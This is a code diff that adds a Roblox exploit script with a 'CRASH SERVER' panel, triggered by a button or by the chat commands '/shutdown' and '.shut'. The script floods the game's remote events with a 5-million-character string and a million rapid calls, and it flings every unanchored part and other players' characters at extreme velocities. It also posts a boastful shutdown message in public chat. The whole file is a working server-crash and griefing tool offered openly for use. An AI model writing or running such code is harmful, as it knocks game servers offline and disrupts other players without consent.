@@ -1,0 +1,242 @@
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local RunService = game:GetService("RunService")
+local TextChatService = game:GetService("TextChatService")
+local UserInputService = game:GetService("UserInputService")
+local localPlayer = Players.LocalPlayer
+local parent = localPlayer:WaitForChild("PlayerGui")
+local dataevents = ReplicatedStorage:FindFirstChild("DataEvents")
+local remote = dataevents and dataevents:FindFirstChild("UpdateTexturesChoice")
+local remote_2 = dataevents and dataevents:FindFirstChild("DataRemoteEvent")
+local q = string.rep("A", 5000000)
+local function getCharacterParts()
+    local F
+    for i, val in ipairs(workspace:GetDescendants()) do
+        F = val:IsA("BasePart") and not val.Anchored
+        if F then
+            pcall(function()
+                val:SetNetworkOwner(localPlayer)
+                val.AssemblyLinearVelocity = Vector3.new(math.random(-1000000, 1000000), math.random(-1000000, 1000000), math.random(-1000000, 1000000))
+                val.AssemblyAngularVelocity = Vector3.new(math.random(-100000, 100000), math.random(-100000, 100000), math.random(-100000, 100000))
+            end)
+        end
+    end
+    for i, val in ipairs(Players:GetPlayers()) do
+        F = val.Character
+        if F then
+            local upv_45 = F:FindFirstChild("HumanoidRootPart")
+            if upv_45 then
+                pcall(function()
+                    upv_45:SetNetworkOwner(localPlayer)
+                    upv_45.AssemblyLinearVelocity = Vector3.new(math.random(-2000000, 2000000), math.random(-2000000, 2000000), math.random(-2000000, 2000000))
+                    upv_45.AssemblyAngularVelocity = Vector3.new(math.random(-500000, 500000), math.random(-500000, 500000), math.random(-500000, 500000))
+                end)
+            end
+            local upv_46 = F:FindFirstChildOfClass("Humanoid")
+            if upv_46 then
+                pcall(function()
+                    upv_46:ChangeState(Enum.HumanoidStateType.Freefall)
+                    upv_46.PlatformStand = true
+                end)
+            end
+        end
+    end
+end
+local function upv_33()
+    pcall(function()
+        if TextChatService.ChatVersion == Enum.ChatVersion.TextChatService then
+            local S = TextChatService:FindFirstChild("TextChannels") and TextChatService.TextChannels:FindFirstChild("RBXGeneral")
+            if S then
+                S:SendAsync("shutting down server thanks to v3z")
+            end
+        else
+            local t = ReplicatedStorage:FindFirstChild("DefaultChatSystemChatEvents")
+            if t and t:FindFirstChild("SayMessageRequest") then
+                t.SayMessageRequest:FireServer("shutting down server thanks to v3z", "All")
+            end
+        end
+    end)
+end
+local function upv_35()
+    if remote then
+        for i = 1, 3 do
+            pcall(function()
+                remote:FireServer(q)
+            end)
+        end
+    end
+    if remote_2 then
+        for i = 1, 1000000 do
+            pcall(function()
+                remote_2:FireServer()
+            end)
+        end
+    end
+end
+local upv_31 = false
+local function upv_36()
+    if upv_31 then
+        return
+    end
+    upv_31 = true
+    upv_33()
+    local connection = RunService.Heartbeat:Connect(function()
+        getCharacterParts()
+    end)
+    task.spawn(upv_35)
+    task.delay(0, function()
+        if connection then
+            connection:Disconnect()
+        end
+        upv_31 = false
+    end)
+end
+localPlayer.Chatted:Connect(function(arg1)
+    if arg1 == ".shut" or arg1 == "/shutdown" then
+        upv_36()
+    end
+end)
+local parent_2 = Instance.new("ScreenGui")
+parent_2.Name = "CrashGui"
+parent_2.ResetOnSpawn = false
+parent_2.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+parent_2.IgnoreGuiInset = true
+parent_2.Parent = parent
+local parent_3 = Instance.new("Frame")
+parent_3.Name = "Panel"
+parent_3.Size = UDim2.new(0, 220, 0, 130)
+parent_3.Position = UDim2.new(0, 24, 0.5, -65)
+parent_3.BackgroundColor3 = Color3.fromRGB(12, 14, 20)
+parent_3.BorderSizePixel = 0
+parent_3.Active = true
+parent_3.Parent = parent_2
+local uICorner = Instance.new("UICorner")
+uICorner.CornerRadius = UDim.new(0, 12)
+uICorner.Parent = parent_3
+local uIStroke = Instance.new("UIStroke")
+uIStroke.Color = Color3.fromRGB(90, 200, 255)
+uIStroke.Thickness = 1.5
+uIStroke.Transparency = 0.25
+uIStroke.Parent = parent_3
+local textLabel = Instance.new("TextLabel")
+textLabel.Size = UDim2.new(1, -54, 0, 20)
+textLabel.Position = UDim2.new(0, 12, 0, 10)
+textLabel.BackgroundTransparency = 1
+textLabel.Text = "creds to xkv3z"
+textLabel.TextXAlignment = Enum.TextXAlignment.Left
+textLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+textLabel.Font = Enum.Font.GothamBold
+textLabel.TextSize = 13
+textLabel.Parent = parent_3
+local parent_4 = Instance.new("TextButton")
+parent_4.Name = "HideBtn"
+parent_4.Size = UDim2.new(0, 24, 0, 20)
+parent_4.Position = UDim2.new(1, -34, 0, 10)
+parent_4.BackgroundColor3 = Color3.fromRGB(26, 32, 46)
+parent_4.BorderSizePixel = 0
+parent_4.Text = "–"
+parent_4.TextColor3 = Color3.fromRGB(160, 220, 255)
+parent_4.Font = Enum.Font.GothamBold
+parent_4.TextSize = 14
+parent_4.AutoButtonColor = false
+parent_4.Parent = parent_3
+local uICorner_2 = Instance.new("UICorner")
+uICorner_2.CornerRadius = UDim.new(0, 5)
+uICorner_2.Parent = parent_4
+local textLabel_2 = Instance.new("TextLabel")
+textLabel_2.Size = UDim2.new(1, -24, 0, 28)
+textLabel_2.Position = UDim2.new(0, 12, 0, 28)
+textLabel_2.BackgroundTransparency = 1
+textLabel_2.Text = "type /shutdown or .shut in chat, or click the button"
+textLabel_2.TextXAlignment = Enum.TextXAlignment.Left
+textLabel_2.TextWrapped = true
+textLabel_2.TextColor3 = Color3.fromRGB(120, 180, 235)
+textLabel_2.Font = Enum.Font.Gotham
+textLabel_2.TextSize = 10
+textLabel_2.Parent = parent_3
+local parent_5 = Instance.new("TextButton")
+parent_5.Name = "CrashBtn"
+parent_5.Size = UDim2.new(1, -24, 0, 34)
+parent_5.Position = UDim2.new(0, 12, 1, -46)
+parent_5.BackgroundColor3 = Color3.fromRGB(50, 130, 210)
+parent_5.BorderSizePixel = 0
+parent_5.Text = "CRASH SERVER"
+parent_5.TextColor3 = Color3.fromRGB(255, 255, 255)
+parent_5.Font = Enum.Font.GothamBold
+parent_5.TextSize = 12
+parent_5.AutoButtonColor = false
+parent_5.Parent = parent_3
+local uICorner_3 = Instance.new("UICorner")
+uICorner_3.CornerRadius = UDim.new(0, 8)
+uICorner_3.Parent = parent_5
+local uIStroke_2 = Instance.new("UIStroke")
+uIStroke_2.Color = Color3.fromRGB(160, 230, 255)
+uIStroke_2.Thickness = 1
+uIStroke_2.Transparency = 0.4
+uIStroke_2.Parent = parent_5
+parent_5.MouseButton1Click:Connect(upv_36)
+local parent_6 = Instance.new("TextButton")
+parent_6.Name = "RestorePill"
+parent_6.Size = UDim2.new(0, 46, 0, 24)
+parent_6.Position = UDim2.new(0, 24, 0.5, -12)
+parent_6.BackgroundColor3 = Color3.fromRGB(18, 22, 32)
+parent_6.BorderSizePixel = 0
+parent_6.Text = "xk"
+parent_6.TextColor3 = Color3.fromRGB(120, 220, 255)
+parent_6.Font = Enum.Font.GothamBold
+parent_6.TextSize = 11
+parent_6.AutoButtonColor = false
+parent_6.Visible = false
+parent_6.Parent = parent_2
+local uICorner_4 = Instance.new("UICorner")
+uICorner_4.CornerRadius = UDim.new(1, 0)
+uICorner_4.Parent = parent_6
+local uIStroke_3 = Instance.new("UIStroke")
+uIStroke_3.Color = Color3.fromRGB(100, 200, 255)
+uIStroke_3.Thickness = 1.4
+uIStroke_3.Transparency = 0.35
+uIStroke_3.Parent = parent_6
+parent_4.MouseButton1Click:Connect(function()
+    parent_3.Visible = false
+    parent_6.Visible = true
+    parent_6.Position = UDim2.new(parent_3.Position.X.Scale, parent_3.Position.X.Offset, parent_3.Position.Y.Scale, parent_3.Position.Y.Offset)
+end)
+parent_6.MouseButton1Click:Connect(function()
+    parent_3.Visible = true
+    parent_6.Visible = false
+end)
+local upv_40 = false
+local upv_41 = nil
+local upv_42 = nil
+local upv_39 = parent_3
+local function upv_43(targetPos, input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        upv_40 = true
+        upv_39 = targetPos
+        upv_41 = input.Position
+        upv_42 = targetPos.Position
+    end
+end
+parent_3.InputBegan:Connect(function(arg1)
+    upv_43(parent_3, arg1)
+end)
+textLabel.InputBegan:Connect(function(arg1)
+    upv_43(parent_3, arg1)
+end)
+textLabel_2.InputBegan:Connect(function(arg1)
+    upv_43(parent_3, arg1)
+end)
+parent_6.InputBegan:Connect(function(arg1)
+    upv_43(parent_6, arg1)
+end)
+UserInputService.InputChanged:Connect(function(input)
+    if upv_40 and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+        local C = input.Position - upv_41
+        upv_39.Position = UDim2.new(upv_42.X.Scale, upv_42.X.Offset + C.X, upv_42.Y.Scale, upv_42.Y.Offset + C.Y)
+    end
+end)
+UserInputService.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        upv_40 = false
+    end
+end)
